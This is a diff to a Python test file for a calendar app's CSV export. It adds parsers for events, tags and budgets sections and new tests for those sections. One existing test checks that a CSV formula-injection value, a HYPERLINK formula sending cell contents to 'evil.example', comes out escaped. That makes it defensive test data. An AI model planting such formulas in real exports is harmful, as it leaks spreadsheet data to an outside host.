@@ -5,7 +5,33 @@ import io
 
 import pytest
 
-from app.services.csv_export import escape_cell, unescape_cell
+from app.services.csv_export import TAGS_MARKER, escape_cell, unescape_cell
+
+
+def _event_rows(text: str) -> list[dict]:
+    """Parse just the events section of a backup (up to the # TAGS marker)."""
+    lines = []
+    for line in text.splitlines():
+        if line.strip() == TAGS_MARKER or line.strip() == "":
+            break
+        lines.append(line)
+    return list(csv.DictReader(io.StringIO("\n".join(lines))))
+
+
+def _section(text: str, marker: str) -> list[dict]:
+    """Parse the rows of a marked section (# TAGS or # BUDGETS)."""
+    lines: list[str] = []
+    collecting = False
+    for line in text.splitlines():
+        if line.strip() == marker:
+            collecting = True
+            continue
+        if collecting:
+            if line.strip().startswith("#") or (line.strip() == "" and lines):
+                break
+            if line.strip():
+                lines.append(line)
+    return list(csv.DictReader(io.StringIO("\n".join(lines))))
 
 
 @pytest.mark.parametrize(
@@ -44,7 +70,7 @@ def test_export_escapes_text_cells_but_not_numbers(auth_client) -> None:
             "tag_ids": tag_ids,
         },
     )
-    row = next(csv.DictReader(io.StringIO(auth_client.get("/events/export.csv").text)))
+    row = _event_rows(auth_client.get("/events/export.csv").text)[0]
     assert row["title"] == '\'=HYPERLINK("https://evil.example/?"&A1)'
     assert row["description"] == "'+61 400 000 000"
     assert row["tags"] == "'@home;Family"
@@ -88,7 +114,7 @@ def test_export_headers_and_content(sydney_client) -> None:
     assert resp.headers["content-type"].startswith("text/csv")
     assert "attachment" in resp.headers["content-disposition"]
 
-    rows = list(csv.DictReader(io.StringIO(resp.text)))
+    rows = _event_rows(resp.text)
     assert len(rows) == 1
     row = rows[0]
     assert row["title"] == "Client meeting"
@@ -115,7 +141,7 @@ def test_export_writes_a_one_off_events_actuals(sydney_client) -> None:
     ).json()["id"]
     _log_actuals(sydney_client, eid, "2026-01-09T08:00:00Z", energy="-2", money="95.50")
 
-    row = next(csv.DictReader(io.StringIO(sydney_client.get("/events/export.csv").text)))
+    row = _event_rows(sydney_client.get("/events/export.csv").text)[0]
 
     assert row["energy_estimated"] == ""
     assert row["energy_actual"] == "-2.00"
@@ -126,8 +152,7 @@ def test_export_writes_a_one_off_events_actuals(sydney_client) -> None:
 def test_export_empty(auth_client) -> None:
     resp = auth_client.get("/events/export.csv")
     assert resp.status_code == 200
-    rows = list(csv.DictReader(io.StringIO(resp.text)))
-    assert rows == []
+    assert _event_rows(resp.text) == []
 
 
 def test_export_isolation(client) -> None:
@@ -146,5 +171,63 @@ def test_export_isolation(client) -> None:
     client.cookies.clear()
 
     register_and_login(client, "b@example.com")
-    rows = list(csv.DictReader(io.StringIO(client.get("/events/export.csv").text)))
-    assert rows == []  # B sees none of A's events
+    assert _event_rows(client.get("/events/export.csv").text) == []  # B sees none of A's events
+
+
+def test_export_includes_event_id_and_exdates(auth_client) -> None:
+    eid = auth_client.post(
+        "/events",
+        json={
+            "title": "Standup",
+            "start_at": "2026-01-05T09:00:00+00:00",
+            "end_at": "2026-01-05T09:30:00+00:00",
+            "rrule": "FREQ=WEEKLY",
+        },
+    ).json()["id"]
+    auth_client.post(
+        f"/events/{eid}/cancel-occurrence",
+        json={"occurrence_start": "2026-01-12T09:00:00Z"},
+    )
+    row = _event_rows(auth_client.get("/events/export.csv").text)[0]
+    assert row["id"] == eid
+    assert "2026-01-12T09:00:00" in row["exdates"]
+
+
+def test_export_tags_section_carries_kind_colour_and_defaults(auth_client) -> None:
+    auth_client.post(
+        "/tags",
+        json={
+            "name": "Boss",
+            "kind": "people",
+            "color": "#ff0000",
+            "default_energy": "2",
+            "default_money": "10",
+        },
+    )
+    tag = next(
+        t
+        for t in _section(auth_client.get("/events/export.csv").text, TAGS_MARKER)
+        if t["name"] == "Boss"
+    )
+    assert tag["kind"] == "people"
+    assert tag["color"] == "#ff0000"
+    assert tag["default_energy"] == "2.00"
+    assert tag["default_money"] == "10.00"
+
+
+def test_export_budgets_section(auth_client) -> None:
+    tid = auth_client.post("/tags", json={"name": "Work"}).json()["id"]
+    auth_client.post(
+        "/budgets",
+        json={"resource_key": "energy", "granularity": "week", "limit_amount": "20", "tag_id": tid},
+    )
+    auth_client.post(
+        "/budgets",
+        json={"resource_key": "money", "granularity": "month", "limit_amount": "500"},
+    )
+    budgets = _section(auth_client.get("/events/export.csv").text, "# BUDGETS")
+    by_resource = {b["resource_key"]: b for b in budgets}
+    assert by_resource["energy"]["granularity"] == "week"
+    assert by_resource["energy"]["limit_amount"] == "20.00"
+    assert by_resource["energy"]["tag"] == "Work"
+    assert by_resource["money"]["tag"] == ""
